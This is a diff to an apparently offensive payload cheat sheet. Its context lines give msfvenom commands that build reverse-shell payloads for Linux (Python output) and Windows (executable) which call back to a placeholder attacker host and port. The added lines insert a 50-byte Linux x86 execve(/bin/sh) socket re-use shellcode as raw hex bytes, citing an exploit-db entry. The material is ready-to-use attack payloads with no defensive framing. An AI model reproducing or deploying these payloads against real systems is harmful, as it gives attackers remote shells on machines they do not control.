@@ -34,6 +34,14 @@ For Linux
 * Linux: `msfvenom -p linux/x86/shell_reverse_tcp LHOST=attacker_ip LPORT=5678 -f python -o shell_reverse_nonstaged.py`
 * -f python,c...
 
+Linux/x86 - execve(/bin/sh) + Socket Re-Use Shellcode (50 bytes)
+* https://www.exploit-db.com/exploits/34060
+* "\x6a\x02\x5b\x6a\x29\x58\xcd\x80\x48\x89\xc6"
+* "\x31\xc9\x56\x5b\x6a\x3f\x58\xcd\x80\x41\x80"
+* "\xf9\x03\x75\xf5\x6a\x0b\x58\x99\x52\x31\xf6"
+* "\x56\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e"
+* "\x89\xe3\x31\xc9\xcd\x80"
+
 ### 1.2 Executable output
 Windows
 * Windows x86: **`msfvenom -p windows/shell_reverse_tcp LHOST=Attacker_IP LPORT=Attacker_Listener_Port EXITFUNC=thread -f exe -a x86 --platform windows -o win_shell_reverse_nonstaged.exe`**
